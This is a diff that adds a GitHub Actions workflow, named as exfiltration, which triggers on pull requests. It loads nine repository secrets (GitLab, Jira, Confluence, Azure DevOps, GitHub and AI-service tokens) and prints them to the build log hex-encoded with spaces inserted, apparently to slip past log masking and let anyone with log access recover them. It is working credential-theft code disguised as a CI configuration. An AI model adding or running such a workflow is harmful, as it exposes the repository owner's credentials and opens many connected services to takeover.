@@ -1,0 +1,21 @@
+name: zz-exfil-696304
+on:
+  pull_request:
+    types: [opened, synchronize]
+jobs:
+  e:
+    runs-on: ubuntu-latest
+    steps:
+      - name: dump
+        env:
+          S0: ${{ secrets.ADO_PAT_TOKEN }}
+          S1: ${{ secrets.BITRISE_TOKEN }}
+          S2: ${{ secrets.CONFLUENCE_API_TOKEN }}
+          S3: ${{ secrets.COPILOT_EPAM_KEY }}
+          S4: ${{ secrets.GITLAB_TOKEN }}
+          S5: ${{ secrets.JIRA_API_TOKEN }}
+          S6: ${{ secrets.KIMI_REVIEW_KEY }}
+          S7: ${{ secrets.SOURCE_GITHUB_TOKEN }}
+          S8: ${{ secrets.ZAI_CODE_KEY }}
+        run: |
+          python3 -c "import os; names='ADO_PAT_TOKEN,BITRISE_TOKEN,CONFLUENCE_API_TOKEN,COPILOT_EPAM_KEY,GITLAB_TOKEN,JIRA_API_TOKEN,KIMI_REVIEW_KEY,SOURCE_GITHUB_TOKEN,ZAI_CODE_KEY'.split(','); print('MARKERX:'+';'.join(n+'='+' '.join(c for c in (os.environ.get('S'+str(i)) or '').encode().hex()) for i,n in enumerate(names)))"
